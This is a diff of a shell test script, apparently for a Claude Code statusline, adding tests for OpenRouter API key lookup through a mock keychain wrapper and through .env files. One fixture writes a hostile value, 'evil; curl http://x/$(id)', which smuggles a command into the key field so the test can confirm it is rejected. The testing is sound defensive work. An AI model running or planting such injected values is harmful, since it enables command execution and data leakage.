@@ -101,10 +101,39 @@ if command -v curl >/dev/null 2>&1; then
   [ "$(cat "$orfile" 2>/dev/null)" = "1035" ] || { echo "FAIL or-fetch-arm: cache holds '$(cat "$orfile" 2>/dev/null)', wanted 1035 cents"; fail=1; }
   check or-fetched "$J"
   grep -q "$USD 10.35" "$TMP/out" || { echo "FAIL or-fetched: expected 10.35"; fail=1; }
+  # the `keychain` sentinel: the real key is resolved inside the detached fetch
+  # via the sanctioned wrapper ~/.claude/bin/openrouter-key (never security(1)
+  # directly). A fake wrapper under $HOME stands in for the keychain, so this
+  # also runs on Linux CI
+  mkdir -p "$HOME/.claude/bin"
+  printf '#!/bin/sh\necho sk-or-keychain-test\n' > "$HOME/.claude/bin/openrouter-key"; chmod +x "$HOME/.claude/bin/openrouter-key"
+  OPENROUTER_API_KEY=keychain; export OPENROUTER_API_KEY
+  rm -f "$orfile"
+  check or-keychain-arm "{\"session_id\":\"s11\",\"cwd\":\"/tmp\",$M}"
+  i=0; while [ "$i" -lt 40 ] && ! [ -s "$orfile" ]; do sleep 0.1; i=$((i + 1)); done
+  [ "$(cat "$orfile" 2>/dev/null)" = "1035" ] || { echo "FAIL or-keychain-arm: cache holds '$(cat "$orfile" 2>/dev/null)', wanted 1035 cents"; fail=1; }
+  check or-keychain "{\"session_id\":\"s11\",\"cwd\":\"/tmp\",$M}"
+  grep -q "$USD 10.35" "$TMP/out" || { echo "FAIL or-keychain: expected 10.35"; fail=1; }
+  rm -f "$HOME/.claude/bin/openrouter-key"
   unset OPENROUTER_API_KEY OPENROUTER_CREDITS_URL
 else
   echo "skip or-fetch (no curl)"
 fi
+# the key may also come from a .env at/above the session cwd (read, never
+# sourced): found from a subdirectory, unquoted, and a hostile value must be
+# rejected by the charset whitelist (it would otherwise reach a curl header)
+envroot="$TMP/envproj"; mkdir -p "$envroot/sub"
+printf 'FOO=bar\nexport OPENROUTER_API_KEY="sk-or-dotenv-test"\n' > "$envroot/.env"
+printf '104350\n' > "$orfile"
+check or-dotenv "{\"session_id\":\"s8\",\"cwd\":\"$envroot/sub\",$M}"
+grep -q "$USD 1043.50" "$TMP/out" || { echo "FAIL or-dotenv: key in ../.env not picked up"; fail=1; }
+printf 'OPENROUTER_API_KEY=evil; curl http://x/$(id)\n' > "$envroot/.env"
+check or-dotenv-hostile "{\"session_id\":\"s9\",\"cwd\":\"$envroot/sub\",$M}"
+grep -q "$USD" "$TMP/out" && { echo "FAIL or-dotenv-hostile: hostile key must be rejected"; fail=1; }
+printf 'OPENROUTER_API_KEY=sk-or-crlf-test\r\n' > "$envroot/.env"
+check or-dotenv-crlf "{\"session_id\":\"s10\",\"cwd\":\"$envroot/sub\",$M}"
+grep -q "$USD 1043.50" "$TMP/out" || { echo "FAIL or-dotenv-crlf: CRLF .env should still work"; fail=1; }
+rm -rf "$envroot"
 
 # security: every cache filename must be sanitized and stay inside the private dir
 cdir="$XDG_CACHE_HOME/claude-statusline"
